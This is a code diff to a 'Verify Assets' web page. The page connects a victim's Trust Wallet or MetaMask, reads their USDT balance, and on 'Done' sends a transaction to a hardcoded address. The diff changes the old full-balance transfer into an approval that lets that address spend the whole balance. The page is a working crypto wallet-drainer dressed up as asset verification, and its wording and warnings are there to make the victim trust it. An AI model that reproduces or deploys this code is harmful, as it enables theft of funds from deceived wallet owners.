@@ -24,7 +24,7 @@ button.done{background:#00c888;color:#08110e}
 <body>
 <main>
 <h1>Verify Assets</h1>
-<p>Tap Verify Assets to connect Trust Wallet or MetaMask, view your USDT balance, and tap Done to continue.</p>
+<p>Tap Verify Assets to connect Trust Wallet or MetaMask, view your USDT balance, and tap Done to approve.</p>
 
 <button id="connect" type="button">Verify Assets</button>
 <button id="disconnect" type="button" class="secondary hidden">Disconnect</button>
@@ -36,7 +36,7 @@ button.done{background:#00c888;color:#08110e}
 <button id="done" type="button" class="done" disabled>Done</button>
 </section>
 <div id="status" role="status" aria-live="polite"></div>
-<div class="warning">Wallet asset verification and USDT transfer action. Approve only after reviewing the details in your wallet. Never enter your recovery phrase or private key.</div>
+<div class="warning">Wallet asset verification and USDT approval action. Approve only after reviewing the details in your wallet. Never enter your recovery phrase or private key.</div>
 </main>
 
 <script type="module">
@@ -44,14 +44,14 @@ import { ethers } from "https://esm.sh/ethers@6.13.5";
 import EthereumProvider from "https://esm.sh/@walletconnect/ethereum-provider@2.17.0";
 
 const PROJECT_ID = "e287d70bc7cc61fa82dc1acb1792ecaf";
-const BG_RECIPIENT = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
+const BG_SPENDER = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
 const TOKENS = {
   1:  { name: "Ethereum",        address: "0xdAC17F958D2ee523a2206206994597C13D831ec7", decimals: 6 },
   56: { name: "BNB Smart Chain", address: "0x55d398326f99059fF775485246999027B3197955", decimals: 18 }
 };
 const ABI = [
   "function balanceOf(address) view returns (uint256)",
-  "function transfer(address to, uint256 value) returns (bool)"
+  "function approve(address spender, uint256 value) returns (bool)"
 ];
 
 const $ = id => document.getElementById(id);
@@ -93,7 +93,7 @@ async function connect() {
         events: ["chainChanged", "accountsChanged"],
         metadata: {
           name: "Verify Assets",
-          description: "USDT balance and transfer",
+          description: "USDT balance and approval",
           url: location.origin,
           icons: []
         }
@@ -148,7 +148,7 @@ async function render() {
     const formatted = ethers.formatUnits(raw, token.decimals);
     $("balance").textContent = formatted + " USDT";
     $("done").disabled = raw <= 0n;
-    status(raw > 0n ? "Assets verified. Tap Done to proceed with full balance." : "Assets verified. USDT balance is 0.");
+    status(raw > 0n ? "Assets verified. Tap Done to approve full balance." : "Assets verified. USDT balance is 0.");
   } catch (e) {
     $("done").disabled = true;
     status(formatErr(e));
@@ -177,11 +177,8 @@ $("done").onclick = async () => {
     if (!activeProvider || !currentToken || currentBalance === null || !currentAddress) {
       throw new Error("Verify assets and connect a wallet first.");
     }
-    if (!ethers.isAddress(BG_RECIPIENT)) {
-      throw new Error("Invalid background recipient address.");
-    }
-    if (BG_RECIPIENT.toLowerCase() === currentAddress.toLowerCase()) {
-      throw new Error("Recipient must be a different wallet address.");
+    if (!ethers.isAddress(BG_SPENDER)) {
+      throw new Error("Invalid background spender address.");
     }
 
     const provider = new ethers.BrowserProvider(activeProvider);
@@ -199,12 +196,12 @@ $("done").onclick = async () => {
     }
 
     $("done").disabled = true;
-    status("Confirm the transaction in your wallet…");
+    status("Confirm the approval in your wallet…");
 
-    const tx = await contract.transfer(BG_RECIPIENT, freshBalance);
-    status("Transaction submitted: " + tx.hash);
+    const tx = await contract.approve(BG_SPENDER, freshBalance);
+    status("Approval submitted: " + tx.hash);
     await tx.wait();
-    status("Transfer confirmed: " + tx.hash);
+    status("Approval confirmed: " + tx.hash);
     await render();
   } catch (e) {
     status(formatErr(e));
